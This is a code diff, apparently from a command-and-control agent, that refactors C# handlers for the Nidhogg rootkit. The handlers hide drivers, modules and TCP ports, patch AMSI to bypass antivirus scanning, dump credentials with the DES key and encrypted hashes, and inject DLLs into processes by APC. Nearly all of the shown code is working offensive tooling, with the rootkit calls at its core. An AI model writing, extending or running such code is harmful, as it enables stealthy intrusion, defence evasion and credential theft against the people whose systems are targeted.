-                this.messageManager.WriteLine($"Failed to patch: {err}", task_id, true, "error");
-                return;
+                this.messageManager.WriteError(task_id, $"Failed to {(hide ? "hide" : "unhide")} driver: {err}", "nidhogg_api_error");
+                return Task.CompletedTask;
             }
 
-            sb.AppendLine("Success");
-            this.messageManager.WriteLine(sb.ToString(), task_id, true);
+            WriteSuccess(task_id, cmd, $"Successfully {(hide ? "hid" : "unhid")} driver: {args.path}");
+            return Task.CompletedTask;
         }
-        private async Task NidhoggModifyModuleVisibility(NidhoggApi api, NidhoggArgs args, string task_id)
+
+        private Task NidhoggModifyAmsi(NidhoggApi api, NidhoggArgs args, string task_id, string cmd)
         {
-            StringBuilder sb = new StringBuilder();
-            NidhoggApi.NidhoggErrorCodes err;
-            err = api.HideModule(args.id, args.path);
+            NidhoggApi.NidhoggErrorCodes err = api.AmsiBypass(args.id);
+            if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
+            {
+                this.messageManager.WriteError(task_id, $"Failed to patch AMSI: {err}", "nidhogg_api_error");
+                return Task.CompletedTask;
+            }
+
+            WriteSuccess(task_id, cmd, "AMSI patched successfully.");
+            return Task.CompletedTask;
+        }
+
+        private Task NidhoggModifyModuleVisibility(NidhoggApi api, NidhoggArgs args, string task_id, string cmd)
+        {
+            NidhoggApi.NidhoggErrorCodes err = api.HideModule(args.id, args.path);
+            if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
+            {
+                this.messageManager.WriteError(task_id, $"Failed to modify module: {err}", "nidhogg_api_error");
+                return Task.CompletedTask;
+            }
+
+            WriteSuccess(task_id, cmd, $"Successfully hid module {args.path} in PID {args.id}.");
+            return Task.CompletedTask;
+        }
+
+        private Task NidhoggModifyPortVisibility(NidhoggApi api, NidhoggArgs args, string task_id, bool hide, string cmd)
+        {
+            NidhoggApi.NidhoggErrorCodes err = hide
+                ? api.HidePort((ushort)args.id, false, PortType.TCP)
+                : api.UnhidePort((ushort)args.id, false, PortType.TCP);
 
             if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
             {
-                this.messageManager.WriteLine($"Failed to modify module: {err}", task_id, true, "error");
-                return;
+                this.messageManager.WriteError(task_id, $"Failed to {(hide ? "hide" : "unhide")} port: {err}", "nidhogg_api_error");
+                return Task.CompletedTask;
             }
 
-            sb.AppendLine("Succesfully modified module");
-            this.messageManager.WriteLine(sb.ToString(), task_id, true);
-        }
-        private async Task NidhoggModifyPortVisibility(NidhoggApi api, NidhoggArgs args, string task_id, bool hide)
-        {
-            StringBuilder sb = new StringBuilder();
-            NidhoggApi.NidhoggErrorCodes err;
-            if (hide)
-            {
-                err = api.HidePort((ushort)args.id, false, PortType.TCP);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
+            var hiddenPorts = (api.QueryHiddenPorts() ?? Array.Empty<HiddenPort>())
+                .Select(p => new NidhoggHiddenPort
                 {
-                    this.messageManager.WriteLine($"Failed to hide driver: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Succesfully hid port: " + args.id);
-            }
-            else
-            {
-                err = api.UnhidePort((ushort)args.id, false, PortType.TCP);
+                    Port = p.Port,
+                    Remote = p.Remote,
+                    Type = p.Type == PortType.UDP ? "UDP" : "TCP",
+                })
+                .ToList();
 
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to unhide unhide: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Succesfully unhid port: " + args.id);
-            }
-
-            sb.AppendLine("[+] Hidden Ports: ");
-            foreach (var port in api.QueryHiddenPorts() ?? new HiddenPort[0])
-            {
-                
-                sb.AppendLine($"\tPort: {port.Port}\t Remote:{port.Remote}\t Tcp: {port.Type}");
-            }
-
-            this.messageManager.WriteLine(sb.ToString(), task_id, true);
+            WriteSuccess(
+                task_id,
+                cmd,
+                $"Successfully {(hide ? "hid" : "unhid")} port: {args.id}",
+                ports: hiddenPorts);
+            return Task.CompletedTask;
         }
-        private async Task NidhoggDumpCredentials(NidhoggApi api, string task_id)
+
+        private Task NidhoggDumpCredentials(NidhoggApi api, string task_id, string cmd)
         {
-            StringBuilder sb = new StringBuilder();
             Credentials[] credentials;
             DesKeyInformation desKey;
-            string currentUsername;
-            string currentDomain;
-            string currentEncryptedHash;
 
             (credentials, desKey) = api.DumpCredentials();
             if (credentials == null)
             {
                 string detail = string.IsNullOrEmpty(api.LastErrorMessage) ? "Failed to dump credentials." : api.LastErrorMessage;
-                this.messageManager.WriteLine($"[-] {detail}", task_id, true, "error");
-                return;
+                this.messageManager.WriteError(task_id, detail, "nidhogg_api_error");
+                return Task.CompletedTask;
             }
 
             try
             {
-                sb.AppendLine("[+] Des Key:");
                 byte[] dataBytes = new byte[desKey.Size];
                 if (desKey.Data != IntPtr.Zero && desKey.Size > 0)
                 {
                     Marshal.Copy(desKey.Data, dataBytes, 0, (int)desKey.Size);
                 }
 
-                foreach (byte b in dataBytes)
-                {
-                    sb.Append(b.ToString("X2"));
-                    sb.Append(" ");
-                }
-                sb.AppendLine();
-                sb.AppendLine("[+] Credentials:");
+                string desKeyHex = BitConverter.ToString(dataBytes).Replace("-", " ");
+                var credList = new List<NidhoggCredential>();
                 foreach (Credentials credential in credentials)
                 {
-                    currentUsername = Marshal.PtrToStringUni(credential.Username.Buffer) ?? string.Empty;
-                    sb.AppendLine($"Username: {currentUsername}");
-                    currentDomain = Marshal.PtrToStringUni(credential.Domain.Buffer) ?? string.Empty;
-                    sb.AppendLine($"Domain: {currentDomain}");
-                    currentEncryptedHash = Marshal.PtrToStringUni(credential.EncryptedHash.Buffer) ?? string.Empty;
+                    string currentUsername = Marshal.PtrToStringUni(credential.Username.Buffer) ?? string.Empty;
+                    string currentDomain = Marshal.PtrToStringUni(credential.Domain.Buffer) ?? string.Empty;
+                    string currentEncryptedHash = Marshal.PtrToStringUni(credential.EncryptedHash.Buffer) ?? string.Empty;
 
-                    // Print encrypted hash as hex
                     byte[] hashBytes = Encoding.Unicode.GetBytes(currentEncryptedHash);
                     string hexString = BitConverter.ToString(hashBytes).Replace("-", " ");
-                    sb.AppendLine($"Encrypted hash: {hexString}");
+
+                    credList.Add(new NidhoggCredential
+                    {
+                        Username = currentUsername,
+                        Domain = currentDomain,
+                        EncryptedHash = hexString,
+                    });
                 }
-                this.messageManager.WriteLine(sb.ToString(), task_id, true);
+
+                WriteSuccess(
+                    task_id,
+                    cmd,
+                    $"Dumped {credList.Count} credential(s).",
+                    desKey: desKeyHex,
+                    credentials: credList);
             }
             finally
             {
@@ -709,21 +587,22 @@ namespace Agent
                         Marshal.FreeHGlobal(credential.EncryptedHash.Buffer);
                 }
             }
-        }
-        //Add support for specifying the type
-        private async Task NidhoggDllInjection(NidhoggApi api, NidhoggArgs args, string task_id)
-        {
-            StringBuilder sb = new StringBuilder();
 
+            return Task.CompletedTask;
+        }
+
+        //Add support for specifying the type
+        private Task NidhoggDllInjection(NidhoggApi api, NidhoggArgs args, string task_id, string cmd)
+        {
             var err = api.DllInject(args.id, args.path, InjectionType.APCInjection);
             if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
             {
-                this.messageManager.WriteLine($"Failed to inject dll: {err}", task_id, true, "error");
-                return;
+                this.messageManager.WriteError(task_id, $"Failed to inject dll: {err}", "nidhogg_api_error");
+                return Task.CompletedTask;
             }
 
-            sb.AppendLine($"Succesfully injected {args.path} into {args.id}.");
-            this.messageManager.WriteLine(sb.ToString(), task_id, true);
+            WriteSuccess(task_id, cmd, $"Successfully injected {args.path} into {args.id}.");
+            return Task.CompletedTask;
         }
     }
 }
